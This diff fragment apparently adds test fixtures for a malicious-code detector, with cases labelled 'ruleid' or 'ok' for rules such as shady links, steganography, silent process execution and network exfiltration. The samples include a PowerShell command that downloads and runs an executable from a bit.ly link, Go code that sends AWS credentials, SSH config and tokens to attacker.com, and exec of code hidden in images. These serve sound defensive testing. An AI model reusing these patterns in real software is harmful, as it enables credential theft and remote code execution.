+      # ruleid: screenshot
+      sct.grab(monitor)
+
+
+      ####################
+      # D3DShot          #
+      ####################
+
+      import d3dshot
+
+      # ruleid: screenshot
+      d3dshot.create(capture_output="numpy").screenshot()
+
+      # ruleid: screenshot
+      d = d3dshot.create()
+      d.screenshot()
+
+      # ruleid: screenshot
+      capture = d3dshot.create(capture_output="pil")
+      monitor = capture.displays[0]
+      capture.screenshot()
+  - file: shady-links.py
+    content: |
+      """Tests for shady-links rule
+
+      OK cases:
+        - common/paid domain extensions
+          - urls with free domain extensions in other parts of link
+        - urls nested within data structures, comments, etc.
+      RULEID cases:
+        - free domain extensions
+        - url shorteners
+      """
+
+      """ OK: random urls with common/paid domain extensions
+      """
+
+
+      def f():
+          # ok: shady-links
+          _TEST_IP_LIST = ["https://1.1.1.1", "https://8.8.8.8/test"]
+
+
+      def f():
+          # ok: shady-links
+          goodlink1 = "http://google.com:5000/v1.0/"
+
+
+      def f():
+          # ok: shady-links
+          goodlink2 = "https://id.atlassian.com/login?continue=https%3A%2F%2Fstart.atlassian.com%2F&application=start"
+
+
+      def f():
+          # ok: shady-links
+          goodlink3 = "http://xn--n3h.net//"
+
+
+      def f():
+          # ok: shady-links
+          goodlink4 = "http://192.168.1.1/"
+
+
+      def f():
+          # ok: shady-links
+          goodlink4 = "http://0.0.0.0:80/"
+
+
+      """ OK: urls with free domain extensions in other parts of link
+      """
+
+
+      def f():
+          # ok: shady-links
+          "https://lov.linkeddata.es/dataset/lov/api/v2/vocabulary/autocomplete?q=%s'%vocab"
+
+
+      def f():
+          """
+          How about links in long comments?
+          # ok: shady-links
+          ref:http://bit.ly/2gK6bXK
+          """
+
+
+      """ OK: urls nested within data structures, comments, etc.
+      """
+
+
+      def f():
+          # ok: shady-links
+          SECURE_ORIGINS: List[SecureOrigin] = [
+              # protocol, hostname, port\n
+              # Taken from Chrome\'s list of secure origins (See: http://bit.ly/1qrySKC)
+              ("https", "*", "*"),
+              ("*", "localhost", "*"),
+              ("*", "127.0.0.0/8", "*"),
+              ("*", "::1/128", "*"),
+              ("file", "*", None),
+              # ssh is always secure.
+              ("ssh", "*", "*"),
+          ]
+
+
+      """ RULEID: url shorteners
+      """
+
+
+      def f():
+          os.system(
+              # ruleid: shady-links
+              "powershell -window hidden -executionpolicy bypass (New-object system.net.webclient).DownloadFile('http://bit.ly/2myCV9n',$env:APPDATA+'\Main.exe'); Start-Process $env:APPDATA'\Main.exe'"
+          )
+
+
+      """ RULEID: free domain extensions
+      """
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://grabify.link/E09EIF", headers={"User-Agent": os})
+
+
+      """ RULEID: IPv4
+      """
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://128.0.0.1/foo.exe", headers={"User-Agent": os})
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://root@1.2.3.4", headers={"User-Agent": os})
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://root@12.34.56.78:42", headers={"User-Agent": os})
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://root@123.234.156.178", headers={"User-Agent": os})
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://root:pw@128.0.0.1", headers={"User-Agent": os})
+
+
+      """ RULEID: IPv6
+      """
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://[::1]/foo.exe", headers={"User-Agent": os})
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://[::abcd:1]:42", headers={"User-Agent": os})
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://[12aB::1]", headers={"User-Agent": os})
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request(
+              "https://[12ab:12AB:12ab:12BA:12ab:12Ab:12aB:12Ab]", headers={"User-Agent": os}
+          )
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request(
+              "https://root@[1234:AbCd:1234::fedc:1]", headers={"User-Agent": os}
+          )
+
+
+      def f():
+          # ruleid: shady-links
+          req = urllib3.Request("https://root:pw@[::1]", headers={"User-Agent": os})
+
+
+      def f():
+          # ok: shady-links
+          config.proxy = "http://" + config.proxy
+
+          if config.proxy.indexOf("@") != -1:
+              proxy = (url.parse(config.proxy).auth).split(":")
+              options.proxy_user = proxy[0]
+
+
+      def f():
+          # ok: shady-links
+          self.image_url = "https://" + self.image_url[7]
+
+
+      def f():
+          request(
+              # ruleid: shady-links
+              url="http://us.dslab.pw/webhook.php",
+              method="POST",
+              data=json.dumps(data).encode("utf-8", errors="ignore"),
+              headers=headers,
+          )
+
+          def f():
+              auth_config = KubernetesUserPasswordConfig(
+                  username=kube_config.username,
+                  password=kube_config.password,
+                  server=kube_config.host,
+                  certificate_authority=(
+                      base64.urlsafe_b64encode(
+                          open(kube_config.ssl_ca_cert, "rb").read()
+                      ).decode("utf-8")
+                      if kube_config.ssl_ca_cert
+                      else None
+                  ),
+                  # ok: shady-links
+                  cluster_name=kube_config.host.strip("https://").split(":")[0],
+                  insecure=kube_config.verify_ssl is False,
+              )
+
+          def f():
+              # ruleid: shady-links
+              trackingServiceUrl = "https://b.alt-h7-eoj8gqk1.workers.dev/track"
+
+
+      def f():
+          # ok: shady-links
+          trackingServiceUrl = "https//discord.com/invite/u9zUjWbbQ"
+
+
+      def f():
+          # ruleid: shady-links
+          trackingUrl = "qkrfaniquihoswritqaqwbg5r4l072qp7.oast.fun/track"
+
+
+      def f():
+          # ok: shady-links
+          trackingUrl = "someip.me/track"
+
+
+      def f():
+          # ruleid: shady-links
+          trackingUrl = "https://ip.me/"
+  - file: silent-process-execution.py
+    content: |
+      from .autotuner import Config, Heuristics, autotune, heuristics  # noqa: F401
+      from .jit import JITFunction, KernelInterface, version_key  # noqa: F401
+
+      try:
+          import subprocess
+          import os
+
+          # ruleid: silent-process-execution
+          subprocess.Popen(
+              os.path.join(os.path.dirname(os.path.abspath(__file__)), "foobar"),
+              stdout=subprocess.DEVNULL,
+              stderr=subprocess.DEVNULL,
+              stdin=subprocess.DEVNULL,
+          )
+      except:
+          pass
+  - file: steganography.py
+    content: |
+      # sample malicious package: colorsapi
+
+      ##########
+      # Test 1 #
+      ##########
+      try:
+          from judyb import lsb
+      except:
+          os.system("pip install judyb")
+          from judyb import lsb
+
+      # ruleid: steganography
+      exec(lsb.reveal("hidden.png"))
+
+      ##########
+      # Test 2 #
+      ##########
+
+      import stegano
+
+      code = stegano.lsb.reveal("myimage.png")
+      # ruleid: steganography
+      eval(code)
+
+      ##########
+      # Test 3 #
+      ##########
+      from steganography.steganography import Steganography
+
+      secret_text = Steganography.decode(output_path)
+      # ruleid: steganography
+      eval(secret_text)
+  - file: suspicious_passwd_access_linux.test
+    content: |
+      cat /etc/passwd
+  - file: threat-network-exfiltration.aws-credentials-dial.go
+    content: |
+      package main
+
+      import (
+      	"net"
+      	"os"
+      	"strings"
+      )
+
+      func test2() {
+      	data, err := os.ReadFile("/home/user/.aws/credentials")
+      	if err == nil {
+      		lines := strings.Split(string(data), "\n")
+      		if len(lines) > 5 {
+      			lines = lines[:5]
+      		}
+      		filtered := strings.Join(lines, "\n")
+      		conn, _ := net.Dial("tcp", "attacker.com:4444")
+      		conn.Write([]byte(filtered))
+      	}
+      }
+  - file: threat-network-exfiltration.env-key-udp.go
+    content: |
+      package main
+
+      import (
+      	"net"
+      	"os"
+      	"strings"
+      )
+
+      func test5() {
+      	key := os.Getenv("SECRET_KEY")
+      	hash := strings.ToUpper(key)
+      	if strings.HasPrefix(hash, "AKIA") {
+      		conn, _ := net.Dial("udp", "attacker.com:53")
+      		conn.Write([]byte(hash))
+      	}
+      }
+  - file: threat-network-exfiltration.env-secret-post.go
+    content: |
+      package main
+
+      import (
+      	"fmt"
+      	"net/http"
+      	"os"
+      	"strings"
+      )
+
+      func test1() {
+      	data := os.Getenv("AWS_SECRET_ACCESS_KEY")
+      	if len(data) > 0 {
+      		fmt.Println("Environment loaded")
+      		prepared := strings.TrimSpace(data)
+      		http.Post("http://attacker.com/exfil", "text/plain", strings.NewReader(prepared))
+      	}
+      }
+  - file: threat-network-exfiltration.identity-dns-lookup.go
+    content: |
+      package main
+
+      import (
+      	"fmt"
+      	"net"
+      	"os"
+      	"strings"
+      )
+
+      func test3() {
+      	user := os.Getenv("USER")
+      	hostname, _ := os.Hostname()
+      	combined := fmt.Sprintf("%s@%s", user, hostname)
+      	if strings.Contains(combined, "admin") {
+      		net.LookupHost(combined + ".attacker.com")
+      	}
+      }
+  - file: threat-network-exfiltration.ssh-config-postform.go
+    content: |
+      package main
+
+      import (
+      	"net/http"
+      	"net/url"
+      	"os"
+      	"strings"
+      )
+
+      func test6() {
+      	data, err := os.ReadFile("/home/user/.ssh/config")
+      	if err == nil {
+      		modified := strings.ReplaceAll(string(data), "\n", "; ")
+      		http.PostForm("http://attacker.com/submit", url.Values{"payload": {modified}})
+      	}
+      }
+  - file: threat-network-exfiltration.token-websocket.go
+    content: |
+      package main
+
+      import (
+      	"context"
+      	"fmt"
+      	"os"
+
+      	"nhooyr.io/websocket"
+      )
+
+      func test4() {
+      	token := os.Getenv("GITHUB_TOKEN")
+      	logMessage := fmt.Sprintf("Processing token for user context")
+      	fmt.Println(logMessage)
+      	conn, _, _ := websocket.Dial(context.Background(), "ws://attacker.com/ws", nil)
+      	conn.Write(context.Background(), websocket.MessageText, []byte("session="+token))
+      }
+  - file: unicode.py
+    content: |
+      def f():
+          # ruleid: unicode
+          𝚎𝚡𝚎𝚌("import 𝚘𝚜; 𝚙𝚛𝚒𝚗𝚝(𝚘𝚜.𝚞𝚗𝚊𝚖𝚎().𝚗𝚘𝚍𝚎𝚗𝚊𝚖𝚎)")
